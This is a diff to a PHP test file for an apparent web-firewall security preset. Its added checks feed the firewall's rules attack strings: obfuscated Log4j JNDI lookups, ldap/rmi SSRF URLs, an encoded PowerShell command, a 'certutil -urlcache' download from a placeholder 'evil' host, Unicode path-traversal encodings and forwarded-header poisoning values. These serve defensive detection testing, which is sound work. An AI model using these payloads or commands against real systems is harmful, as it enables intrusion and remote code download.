@@ -363,6 +363,21 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exploitRe, 'dict://127.0.0.1:11211/stat') === 1
 		&& preg_match($exploitRe, '#{normal}') === 0
 		&& preg_match($exploitRe, 'normal-value') === 0);
+	preset_check('漏洞利用正则扩展覆盖 Log4j 混淆 Lookup/ldap-rmi SSRF/编码命令',
+		is_string($exploit)
+		&& strpos($exploit, 'lower:[a-z]') !== false
+		&& strpos($exploit, '::-j') !== false
+		&& strpos($exploit, 'ldap|ldaps|rmi|iiop') !== false
+		&& strpos($exploit, 'urlcache') !== false
+		&& preg_match($exploitRe, '${${lower:e}nv:FOO}') === 1
+		&& preg_match($exploitRe, '${${upper:d}ns:53}') === 1
+		&& preg_match($exploitRe, '${::-j}ndi:x') === 1
+		&& preg_match($exploitRe, 'ldap://127.0.0.1:389/a') === 1
+		&& preg_match($exploitRe, 'rmi://127.0.0.1:1099/x') === 1
+		&& preg_match($exploitRe, 'powershell -enc SQBFAFgASQBFAFgA') === 1
+		&& preg_match($exploitRe, 'certutil -urlcache -f http://evil/a') === 1
+		&& preg_match($exploitRe, 'ldap-user') === 0
+		&& preg_match($exploitRe, 'normal-value') === 0);
 	preset_check('防 CC 挑战页包含引擎占位符与 HTTP 头',
 		strpos($api->challengeHtml(), 'HTTP/1.1 200 OK') === 0
 		&& strpos($api->challengeHtml(), 'cbk_defender_') !== false);
@@ -605,6 +620,18 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($pathGuardRe, '/%u005c') === 1
 		&& preg_match($pathGuardRe, '/%u2215') === 1
 		&& preg_match($pathGuardRe, '/normal/path') === 0);
+	preset_check('路径污染规则拦截 Unicode 点变体/全角反斜杠与字面反斜杠',
+		$pathGuardRe !== ''
+		&& strpos($pathGuardPath, '%e3%80%82') !== false
+		&& strpos($pathGuardPath, '%ef%bd%a1') !== false
+		&& strpos($pathGuardPath, '%e2%80%a4') !== false
+		&& strpos($pathGuardPath, '%ef%b9%92') !== false
+		&& strpos($pathGuardPath, '%ef%bc%bc') !== false
+		&& strpos($pathGuardPath, '\\x5c') !== false
+		&& preg_match($pathGuardRe, '/%e3%80%82%ef%b9%92') === 1
+		&& preg_match($pathGuardRe, '/%ef%bc%bc') === 1
+		&& preg_match($pathGuardRe, '/..\\admin') === 1
+		&& preg_match($pathGuardRe, '/normal/path') === 0);
 	preset_check('路径污染规则拦截编码换行/回车注入',
 		$pathGuardRe !== ''
 		&& strpos($pathGuardPath, '%0d') !== false
@@ -790,6 +817,7 @@ if (class_exists('SecpresetAPI')) {
 		'secpreset_poison_xhttpmethod_v1' => 'X-HTTP-Method',
 		'secpreset_poison_xorighost_v1' => 'X-Original-Host',
 		'secpreset_poison_xoriguri_v1' => 'X-Original-URI',
+		'secpreset_poison_xorigproto_v1' => 'X-Original-Proto',
 	);
 	$poisonExtraOk = true;
 	foreach ($poisonExtra as $chainName => $headerName) {
@@ -860,6 +888,39 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($portRe, '70000') === 0
 		&& preg_match($portRe, 'abc') === 0
 		&& preg_match($portRe, '443,evil') === 0);
+	$xfwdScheme = isset($chains['secpreset_poison_xfwdscheme_v1']) ? $chains['secpreset_poison_xfwdscheme_v1'] : null;
+	$schemeRe = is_array($xfwdScheme) && isset($xfwdScheme['models']['acl_header#allow']['val'])
+		? '~' . $xfwdScheme['models']['acl_header#allow']['val'] . '~i' : '';
+	preset_check('X-Forwarded-Scheme 非法协议值污染请求被拒绝（缺头放行）',
+		is_array($xfwdScheme) && $xfwdScheme['table'] === '!sec_preset_deny'
+		&& $xfwdScheme['arr']['action'] === 'deny'
+		&& isset($xfwdScheme['models']['acl_header#present'], $xfwdScheme['models']['acl_header#allow'])
+		&& $xfwdScheme['models']['acl_header#present']['header'] === 'X-Forwarded-Scheme'
+		&& $xfwdScheme['models']['acl_header#allow']['header'] === 'X-Forwarded-Scheme'
+		&& intval($xfwdScheme['models']['acl_header#allow']['revers']) === 1
+		&& $schemeRe !== ''
+		&& preg_match($schemeRe, 'https') === 1
+		&& preg_match($schemeRe, 'https,http') === 1
+		&& preg_match($schemeRe, 'wss') === 1
+		&& preg_match($schemeRe, 'javascript') === 0
+		&& preg_match($schemeRe, 'http://evil') === 0);
+	$xfwdSsl = isset($chains['secpreset_poison_xfwdssl_v1']) ? $chains['secpreset_poison_xfwdssl_v1'] : null;
+	$sslRe = is_array($xfwdSsl) && isset($xfwdSsl['models']['acl_header#allow']['val'])
+		? '~' . $xfwdSsl['models']['acl_header#allow']['val'] . '~i' : '';
+	preset_check('X-Forwarded-Ssl 非法布尔值污染请求被拒绝（缺头放行）',
+		is_array($xfwdSsl) && $xfwdSsl['table'] === '!sec_preset_deny'
+		&& $xfwdSsl['arr']['action'] === 'deny'
+		&& isset($xfwdSsl['models']['acl_header#present'], $xfwdSsl['models']['acl_header#allow'])
+		&& $xfwdSsl['models']['acl_header#present']['header'] === 'X-Forwarded-Ssl'
+		&& $xfwdSsl['models']['acl_header#allow']['header'] === 'X-Forwarded-Ssl'
+		&& intval($xfwdSsl['models']['acl_header#allow']['revers']) === 1
+		&& $sslRe !== ''
+		&& preg_match($sslRe, 'on') === 1
+		&& preg_match($sslRe, 'off') === 1
+		&& preg_match($sslRe, 'true') === 1
+		&& preg_match($sslRe, '0') === 1
+		&& preg_match($sslRe, 'on;evil') === 0
+		&& preg_match($sslRe, 'javascript') === 0);
 	$cacheGuard = null;
 	foreach ($GLOBALS['pf_calls'] as $call) {
 		if ($call['method'] === 'addChain' && $call['args'][0] === 'BEGIN'
@@ -946,7 +1007,7 @@ if (class_exists('SecpresetAPI')) {
 	preset_check('未启用 SSL 端口时不写入 HTTP→HTTPS 强制跳转链',
 		!isset($GLOBALS['pf_state']['site1']['chains']['BEGIN']['secpreset_https_redirect_v1']));
 	preset_check('首次应用写入预设版本标记用于后续升级迁移',
-		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v9']));
+		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v10']));
 
 	$syncCalls = 0;
 	foreach ($GLOBALS['pf_apicalls'] as $a) {
@@ -1222,7 +1283,7 @@ if (class_exists('SecpresetAPI')) {
 	$GLOBALS['pf_apicalls'] = array();
 	$GLOBALS['pf_port'] = '';
 	$up1 = $api->applyToVhost('siteup', 'strict');
-	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v9']);
+	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v10']);
 	$GLOBALS['pf_state']['siteup|response']['chains']['BEGIN']['secpreset_resp_hardening_v1']['models'] = array(
 		'mark_remove_header#server' => array('attr' => 'Server', 'val' => '.*'),
 	);
@@ -1253,7 +1314,7 @@ if (class_exists('SecpresetAPI')) {
 		&& in_array('!sec_preset_deny:secpreset_path_guard_v1', $upEdits, true)
 		&& isset($upHard['mark_remove_header#aspnet'], $upHard['mark_remove_header#generator'])
 		&& strpos($upPath, '%2e%2e') !== false
-		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v9'])
+		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v10'])
 		&& $upSync === 1);
 	$GLOBALS['pf_calls'] = array();
 	$GLOBALS['pf_apicalls'] = array();
@@ -1324,6 +1385,13 @@ preset_check('安全页文案说明 SpEL/SSRF 与 X-Forwarded-Port/PATH_INFO 编
 	&& strpos($tpl, 'gopher://') !== false
 	&& strpos($tpl, 'X-Forwarded-Port') !== false
 	&& strpos($tpl, '%u002f') !== false);
+preset_check('安全页文案说明 Log4j 混淆/SSRF 协议与 X-Forwarded-Scheme/Ssl 校验',
+	strpos($tpl, '::-j') !== false
+	&& strpos($tpl, 'certutil') !== false
+	&& strpos($tpl, 'X-Forwarded-Scheme') !== false
+	&& strpos($tpl, 'X-Forwarded-Ssl') !== false
+	&& strpos($tpl, 'X-Original-Proto') !== false
+	&& strpos($tpl, '%e3%80%82') !== false);
 $vhostApi = (string) @file_get_contents($web . '/framework/api/vhost.api.php');
 preset_check('建站成功后按预设自动套用（失败不阻断建站）',
 	strpos($vhostApi, "'secpreset', 'applyForNewVhost'") !== false
